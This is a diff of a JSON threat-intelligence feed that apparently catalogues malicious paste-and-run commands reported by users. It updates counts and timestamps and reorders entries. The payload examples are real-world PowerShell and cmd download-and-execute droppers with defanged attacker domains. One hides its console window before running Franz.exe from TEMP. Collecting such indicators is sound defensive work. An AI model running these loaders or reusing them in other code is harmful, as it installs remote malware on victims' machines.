@@ -825,16 +825,32 @@
   {
     "Pattern": "$p=\"$env:APPDATA\\uni2\\Beautifull.exe\"; New-Item (Split-Path $p) -ItemType Directory -Force | Out-Null; curl.exe -fsL -o \"$p\" \"<URL>\"; if (Test-Path $p) { Start-Process $p }; exit",
     "DistinctPayloadCount": 1,
-    "ReportCount": 3,
+    "ReportCount": 4,
     "FirstSeen": "2026-11-27T08:31:16.530000+00:00",
-    "LastSeen": "2026-12-01T02:59:15.124000+00:00",
+    "LastSeen": "2026-12-02T10:04:29.026000+00:00",
     "ReportIds": [
       "cmwyq2eaq0i5q0omljvzkejxo",
       "cmx42sqse0cf40omlkoxaiu2g",
-      "cmx43ytie0e0l0omlok1sk4lg"
+      "cmx43ytie0e0l0omlok1sk4lg",
+      "cmx5ylitv0aky0oml56q440ks"
     ],
     "PayloadExamples": [
       "$p=\"$env:APPDATA\\uni2\\Beautifull.exe\"; New-Item (Split-Path $p) -ItemType Directory -Force | Out-Null; curl.exe -fsL -o \"$p\" \"https://woodland-furniture[.]com\"; if (Test-Path $p) { Start-Process $p }; exit"
+    ]
+  },
+  {
+    "Pattern": "cmd /c \"curl -sL <URL> >nul\";iex(irm <URL>);exit",
+    "DistinctPayloadCount": 1,
+    "ReportCount": 3,
+    "FirstSeen": "2026-12-02T04:07:32.041000+00:00",
+    "LastSeen": "2026-12-02T10:04:41.133000+00:00",
+    "ReportIds": [
+      "cmx5luhdq09vn0omlx41u0p3g",
+      "cmx5vvpw10a7s0omlyu7z2j38",
+      "cmx5yls7v0ali0omloadflcrb"
+    ],
+    "PayloadExamples": [
+      "cmd /c \"curl -sL https://hotelcapodistella-elba[.]com/KpV >nul\";iex(irm ocaoaooaevcian[.]com/h);exit"
     ]
   },
   {
@@ -849,20 +865,6 @@
     ],
     "PayloadExamples": [
       "$url = \"https://secuius[.]com/yIY\";\n$filename = \"Franz.exe\";\n$path = \"$env:TEMP\";\n$archive = Join-Path $path \"d19JSWg2.zip\";\n$filepath = Join-Path $path $filename;\n$signature = @\"\nusing System;\nusing System.Runtime.InteropServices;\npublic class Win32 {\n\t[DllImport(\"kernel32.dll\")]\n\tpublic static extern IntPtr GetConsoleWindow();\n\t[DllImport(\"user32.dll\")]\n\tpublic static extern bool ShowWindow(IntPtr hWnd, int nCmdShow);\n}\n\"@;\nAdd-Type $signature;\n$hwnd = [Win32]::GetConsoleWindow();\nif($hwnd -ne [IntPtr]::Zero)\n{\n\t[Win32]::ShowWindow($hwnd, 0);\n}\nNew-Item -Path $path -ItemType Directory -Force;\ncurl $url -o $archive;\nExpand-Archive -Path $archive -DestinationPath $path -Force;\nRemove-Item $archive -Force;\nStart-Process $filepath;\nexit"
-    ]
-  },
-  {
-    "Pattern": "cmd /c \"curl -sL <URL> >nul\";iex(irm <URL>);exit",
-    "DistinctPayloadCount": 1,
-    "ReportCount": 2,
-    "FirstSeen": "2026-12-02T04:07:32.041000+00:00",
-    "LastSeen": "2026-12-02T08:48:25.852000+00:00",
-    "ReportIds": [
-      "cmx5luhdq09vn0omlx41u0p3g",
-      "cmx5vvpw10a7s0omlyu7z2j38"
-    ],
-    "PayloadExamples": [
-      "cmd /c \"curl -sL https://hotelcapodistella-elba[.]com/KpV >nul\";iex(irm ocaoaooaevcian[.]com/h);exit"
     ]
   },
   {
